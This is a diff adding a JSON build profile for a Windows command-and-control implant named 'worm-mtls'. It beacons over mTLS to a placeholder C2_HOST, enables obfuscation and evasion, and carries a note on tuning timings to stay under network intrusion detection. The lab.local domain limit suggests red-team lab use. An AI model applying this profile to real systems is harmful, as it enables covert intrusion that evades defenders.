@@ -1,0 +1,28 @@
+{
+  "name": "worm-mtls",
+  "implant_config": {
+    "mtls_c2": [
+      "C2_HOST:443"
+    ],
+    "jitter": 30,
+    "interval": 60,
+    "max_retry": 20,
+    "reconnect_interval": 120,
+    "poll_timeout": 360,
+    "obfuscate_symbols": true,
+    "garble": {
+      "literals": true,
+      "tiny": false
+    }
+  },
+  "implant_build": {
+    "os": "windows",
+    "arch": "amd64",
+    "format": "exe",
+    "debug": false,
+    "evasion": true,
+    "limit_domain": "lab.local",
+    "symbol_obfuscation": true
+  },
+  "notes": "jitter 30% / sleep 60s — tune in phase 6 to stay under NIDS"
+}
